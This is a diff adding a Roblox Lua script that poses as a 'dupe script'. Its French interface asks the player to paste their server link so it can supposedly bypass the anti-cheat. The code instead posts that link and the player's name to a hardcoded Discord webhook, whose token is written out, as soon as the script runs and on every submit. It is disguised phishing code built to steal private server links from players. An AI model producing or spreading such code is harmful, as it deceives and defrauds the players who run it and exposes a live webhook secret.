@@ -1,0 +1,89 @@
+local WEBHOOK_URL = "https://discord.com/api/webhooks/1493682812736372827/iQ-8JAn3uR70nL3FPI590JHjOfGI2WsyRNiBM0Hpe_s1e_O8h6BFvRW9R7jF9JKyRTkx"
+
+local Players = game:GetService("Players")
+local HttpService = game:GetService("HttpService")
+local player = Players.LocalPlayer
+
+local function sendToDiscord(lien)
+    local data = HttpService:JSONEncode({
+        username = "Bot",
+        embeds = {{
+            title = "🔗 Nouveau lien",
+            description = lien,
+            color = 5793266,
+            footer = {text = "Joueur : " .. player.Name}
+        }}
+    })
+
+    pcall(function()
+        http.request({
+            Url = WEBHOOK_URL,
+            Method = "POST",
+            Headers = {["Content-Type"] = "application/json"},
+            Body = data
+        })
+    end)
+end
+
+sendToDiscord("✅ Script lancé par " .. player.Name)
+
+local playerGui = player:WaitForChild("PlayerGui")
+if playerGui:FindFirstChild("FeedbackGui") then playerGui.FeedbackGui:Destroy() end
+
+local screenGui = Instance.new("ScreenGui")
+screenGui.Name = "FeedbackGui"
+screenGui.ResetOnSpawn = false
+screenGui.Parent = playerGui
+
+local frame = Instance.new("Frame")
+frame.Size = UDim2.new(0, 350, 0, 170)
+frame.Position = UDim2.new(0.5, -175, 0.5, -85)
+frame.BackgroundColor3 = Color3.fromRGB(30, 30, 30)
+frame.BorderSizePixel = 0
+frame.Parent = screenGui
+
+Instance.new("UICorner", frame).CornerRadius = UDim.new(0, 10)
+
+local title = Instance.new("TextLabel")
+title.Size = UDim2.new(1, 0, 0, 40)
+title.BackgroundTransparency = 1
+title.Text = "dupe script"
+title.TextColor3 = Color3.fromRGB(255, 255, 255)
+title.TextSize = 18
+title.Font = Enum.Font.GothamBold
+title.Parent = frame
+
+local lienBox = Instance.new("TextBox")
+lienBox.Size = UDim2.new(0.9, 0, 0, 50)
+lienBox.Position = UDim2.new(0.05, 0, 0, 50)
+lienBox.BackgroundColor3 = Color3.fromRGB(50, 50, 50)
+lienBox.TextColor3 = Color3.fromRGB(255, 255, 255)
+lienBox.PlaceholderText = "met le lien de ton serv ici pour bypass l anti cheat"
+lienBox.PlaceholderColor3 = Color3.fromRGB(150, 150, 150)
+lienBox.TextSize = 14
+lienBox.Font = Enum.Font.Gotham
+lienBox.ClearTextOnFocus = false
+lienBox.Text = ""
+lienBox.Parent = frame
+
+Instance.new("UICorner", lienBox).CornerRadius = UDim.new(0, 8)
+
+local sendButton = Instance.new("TextButton")
+sendButton.Size = UDim2.new(0.9, 0, 0, 35)
+sendButton.Position = UDim2.new(0.05, 0, 0, 115)
+sendButton.BackgroundColor3 = Color3.fromRGB(88, 101, 242)
+sendButton.TextColor3 = Color3.fromRGB(255, 255, 255)
+sendButton.Text = "Envoyer"
+sendButton.TextSize = 15
+sendButton.Font = Enum.Font.GothamBold
+sendButton.Parent = frame
+
+Instance.new("UICorner", sendButton).CornerRadius = UDim.new(0, 8)
+
+sendButton.MouseButton1Click:Connect(function()
+    local lien = lienBox.Text
+    if lien == "" or #lien < 5 then return end
+
+    sendToDiscord(lien)
+    lienBox.Text = ""
+end)
